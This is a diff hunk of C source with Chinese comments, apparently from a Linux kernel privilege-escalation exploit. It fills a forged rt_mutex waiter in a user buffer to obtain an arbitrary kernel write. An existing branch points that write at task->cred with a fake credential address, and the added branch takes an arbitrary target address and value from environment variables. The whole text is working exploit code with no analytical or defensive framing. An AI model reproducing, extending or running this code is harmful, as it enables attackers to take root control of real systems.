@@ -2754,7 +2754,12 @@ static void stamp_waiter(void)
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
                 : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
-            if (getenv("G12_CREDHIJACK")) {     /* ★A577: 目标换成 task->cred，写入值换成假 cred 地址 */
+            if (getenv("G12_HIJ_TGT_ABS")) {    /* ★A589: 任意目标/任意值（用于判页面可写性） */
+                *(uint64_t *)(buf + 0x80) = (uint64_t)strtoull(getenv("G12_HIJ_VAL_ABS"), NULL, 0);
+                *(uint64_t *)(buf + 0x90) = (uint64_t)strtoull(getenv("G12_HIJ_TGT_ABS"), NULL, 0);
+                { char _cb2[128]; snprintf(_cb2, sizeof _cb2, "hij tgt=%s val=%s",
+                    getenv("G12_HIJ_TGT_ABS"), getenv("G12_HIJ_VAL_ABS")); mark(_cb2); }
+            } else if (getenv("G12_CREDHIJACK")) {     /* ★A577: 目标换成 task->cred，写入值换成假 cred 地址 */
                 uint64_t _fake = _bufa + 0xE0UL;
                 *(uint64_t *)(buf + 0x80) = _fake;                 /* 写入值 = 假 cred 地址 */
                 *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + 0x7f8ULL;   /* 目标 = task->cred */
